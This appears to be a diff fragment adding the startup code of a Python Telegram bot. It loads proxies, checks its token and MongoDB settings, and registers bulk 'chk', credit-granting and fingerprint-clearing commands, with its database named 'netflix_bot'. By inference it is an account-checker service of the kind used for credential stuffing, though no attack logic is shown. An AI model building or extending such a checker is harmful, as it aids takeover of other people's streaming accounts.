+                if proxy and not proxy.startswith("#"):
+                    VALID_PROXIES.append(proxy)
+    if VALID_PROXIES:
+        print("[*] Proxies: {}".format(len(VALID_PROXIES)))
+    else:
+        print("[*] Running without proxies")
+
+    print("[+] Bot starting...")
+    env_path = os.path.join(os.path.dirname(os.path.abspath(__file__)), ".env")
+    if _ENV_LOADED:
+        print("[*] Loaded .env from {}".format(env_path))
+    else:
+        print("[*] No .env at {} (using process env only)".format(env_path))
+    if not BOT_TOKEN:
+        print("[!] BOT_TOKEN missing")
+        print("    Create .env next to bot.py with:")
+        print("    BOT_TOKEN=123456:ABC...")
+        print("    ADMIN_IDS=1319274974,5654731038")
+        print("    MONGO_URI=mongodb+srv://...")
+        print("    MONGO_DB=netflix_bot")
+        print("    Or in this PowerShell:")
+        print('    $env:BOT_TOKEN="123456:ABC..."')
+        return
+    if ":" not in BOT_TOKEN:
+        print("[!] BOT_TOKEN format bad (need id:secret). length={}".format(len(BOT_TOKEN)))
+        return
+    print("[*] Token ok (id={})".format(BOT_TOKEN.split(":", 1)[0]))
+    if not ADMIN_IDS:
+        print("[!] ADMIN_IDS empty -- no admin commands")
+    else:
+        print("[*] Admins: {}".format(ADMIN_IDS))
+    if not MONGO_URI:
+        print("[!] MONGO_URI not set -- credits will fail until set")
+    else:
+        print("[*] MONGO_URI set (db={})".format(MONGO_DB))
+        try:
+            _credits_col()
+            _users_col()
+            _activity_col()
+            print("[+] Mongo ready db={} collections=users,credits,activity".format(MONGO_DB))
+        except Exception as exc:
+            print("[!] Mongo connect failed: {}".format(exc))
+    try:
+        updater = Updater(BOT_TOKEN, use_context=True)
+    except Exception as exc:
+        print("[!] Updater failed: {}".format(exc))
+        return
+    dp = updater.dispatcher
+    dp.add_handler(CommandHandler("start", start))
+    dp.add_handler(CommandHandler("chk", cmd_chk))
+    dp.add_handler(CommandHandler("bulk", cmd_bulk))
+    dp.add_handler(CommandHandler("status", status))
+    dp.add_handler(CommandHandler("clear", clear_fingerprints))
+    dp.add_handler(CommandHandler("cancel", cmd_cancel))
+    dp.add_handler(CommandHandler("credits", cmd_credits))
+    dp.add_handler(CommandHandler("grant", cmd_grant))
+    dp.add_handler(CommandHandler("setcredits", cmd_setcredits))
+    dp.add_handler(MessageHandler(Filters.document, handle_document))
+    dp.add_handler(MessageHandler(Filters.text & ~Filters.command, handle_text))
+    updater.start_polling()
+    updater.idle()
+
+
+if __name__ == "__main__":
+    main()
